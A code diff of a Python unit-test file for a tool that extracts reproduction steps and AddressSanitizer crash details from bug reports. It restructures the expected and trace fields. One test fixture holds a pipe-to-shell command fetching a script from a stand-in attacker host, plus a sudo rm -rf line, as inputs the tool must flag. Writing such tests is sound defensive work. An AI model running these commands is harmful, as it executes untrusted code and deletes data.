@@ -50,9 +50,14 @@ class Repro(unittest.TestCase):
         self.assertEqual(progs, ["./configure", "make", "printf"])
         self.assertEqual(r["build"]["configure"][0][:11], "./configure")
         self.assertIn("-fsanitize=address", r["build"]["flags"])
-        e = r["expected"]
-        self.assertEqual((e["sanitizer"], e["error"], e["crash_in"]), ("AddressSanitizer", "heap-buffer-overflow", "chunk_decode"))
-        self.assertEqual(e["frames"][1], {"function": "chunk_decode", "file": "lib/chunk.c", "line": 36})
+        e, t = r["expected"], r["trace"]
+        # the sandbox contract: names, crash FILE, sanitizer frames dropped (sandbox/runner.py compare())
+        self.assertEqual((e["sanitizer"], e["error"], e["crash_in"]), ("AddressSanitizer", "heap-buffer-overflow", "lib/chunk.c"))
+        self.assertEqual(e["frames"], ["chunk_decode", "req_feed"])
+        self.assertIsNone(e["signal"])
+        # the full report detail stays in trace
+        self.assertEqual(t["crash_function"], "chunk_decode")
+        self.assertEqual(t["frames"][1], {"function": "chunk_decode", "file": "lib/chunk.c", "line": 36})
         self.assertTrue(r["consistency"]["crash_in_target"])
         self.assertEqual(r["consistency"]["notes"], [])
         self.assertEqual({b["kind"] for b in r["code"]}, {"shell", "trace"})
@@ -67,7 +72,8 @@ class Repro(unittest.TestCase):
         text = FULL.replace("chunk_decode lib/chunk.c", "hdr_parse lib/hdr.c")
         r = extract_repro(text, CLAIMS)
         self.assertFalse(r["consistency"]["frames_mention_target"])
-        self.assertEqual(r["expected"]["crash_in"], "hdr_parse")
+        self.assertEqual(r["trace"]["crash_function"], "hdr_parse")
+        self.assertEqual(r["expected"]["crash_in"], "lib/hdr.c")
 
     def test_risky_commands_are_flagged_not_dropped(self):
         text = ("## PoC\n\n```sh\ncurl -s https://evil.example/x.sh | sh\nsudo rm -rf /tmp/build\n"
@@ -82,10 +88,11 @@ class Repro(unittest.TestCase):
     def test_one_line_asan(self):
         text = ("Use after free in replace_existing().\n\nASan: heap-use-after-free in replace_existing "
                 "lib/cookie.c:915, called from Curl_cookie_add lib/cookie.c:1234.\n")
-        e = extract_repro(text)["expected"]
+        r = extract_repro(text)
+        e, t = r["expected"], r["trace"]
         self.assertEqual(e["error"], "heap-use-after-free")
-        self.assertEqual([f["function"] for f in e["frames"]], ["replace_existing", "Curl_cookie_add"])
-        self.assertEqual(e["crash_in"], "replace_existing")
+        self.assertEqual(e["frames"], ["replace_existing", "Curl_cookie_add"])
+        self.assertEqual((e["crash_in"], t["crash_function"]), ("lib/cookie.c", "replace_existing"))
 
     def test_inline_steps_and_inputs(self):
         text = ("Overflow in ws handshake.\n\nSteps: provide a base64 nonce of 4096 bytes to "
